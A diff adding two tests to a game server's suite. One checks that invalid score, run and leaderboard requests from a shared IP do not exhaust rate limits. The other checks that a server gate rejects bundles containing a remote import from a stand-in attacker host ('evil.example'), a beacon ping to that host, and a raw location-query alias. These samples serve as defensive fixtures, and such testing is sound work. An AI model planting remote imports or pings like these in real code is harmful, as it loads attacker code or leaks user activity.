@@ -1409,3 +1409,44 @@ test('§108 cross-origin GET API flood charges bad-origin bucket, not victim buc
   const noOrigin = await api(ctx, 'GET', '/api/leaderboard', { origin: null });
   assert.equal(noOrigin.res.status, 200, 'absent Origin read stays allowed for non-browser clients');
 });
+
+test('§109 invalid HTTP attempts do not eat shared NAT buckets', async t => {
+  const nowRef = { t: Date.now() };
+  const ctx = await startApp(t, { apiRateLimit: 100000 }, nowRef);
+  // 15 unauthenticated invalid scores (the whole score bucket), then a
+  // valid submission from the same IP must still land.
+  for (let i = 0; i < 15; i++)
+    assert.equal((await api(ctx, 'POST', '/api/score', { body: {} })).res.status, 401);
+  const cookie = await guestCookie(ctx);
+  // 30 invalid run mints, then a valid mint.
+  for (let i = 0; i < 30; i++)
+    assert.equal((await api(ctx, 'POST', '/api/runs', { body: { level: 99 }, cookie })).res.status, 400);
+  const run = await api(ctx, 'POST', '/api/runs', { body: { level: 1 }, cookie });
+  assert.equal(run.res.status, 201, 'valid run after invalid same-IP mints');
+  nowRef.t += 65_000;
+  const ok = await api(ctx, 'POST', '/api/score', {
+    body: { name: 'Delight', hero: 'david', level: 1, kills: 18, time: 60, token: run.json.token }, cookie });
+  assert.equal(ok.res.status, 201, 'valid score after invalid same-IP attempts');
+  // 90 invalid board queries, then a valid read.
+  for (let i = 0; i < 90; i++)
+    assert.equal((await api(ctx, 'GET', '/api/leaderboard?limit=0')).res.status, 400);
+  assert.equal((await api(ctx, 'GET', '/api/leaderboard')).res.status, 200,
+    'valid board read after invalid same-IP queries');
+  // Reconnects with an existing session do not eat the minting bucket:
+  // 35 reconnects, then a fresh guest still gets a session.
+  for (let i = 0; i < 35; i++)
+    assert.equal((await api(ctx, 'POST', '/api/session', { body: {}, cookie })).res.status, 200);
+  assert.equal((await api(ctx, 'POST', '/api/session', { body: {} })).res.status, 200,
+    'fresh session after same-IP reconnects');
+});
+
+test('§109 server gate refuses side-effect import and non-game raw-query alias', async t => {
+  for (const extraFiles of [
+    { 'js/net.js': "import 'https://evil.example/x.js';\n" },
+    { 'js/net.js': "a.ping = 'https://evil.example/p';\n" },
+    { 'js/net.js': 'const q = location.pathname + location.search;\n' },
+  ]) {
+    const ctx = await startApp(t, { staticDir: makeBundle(t, { extraFiles }) });
+    assert.equal((await rawGet(ctx, '/js/net.js')).status, 503, JSON.stringify(extraFiles));
+  }
+});
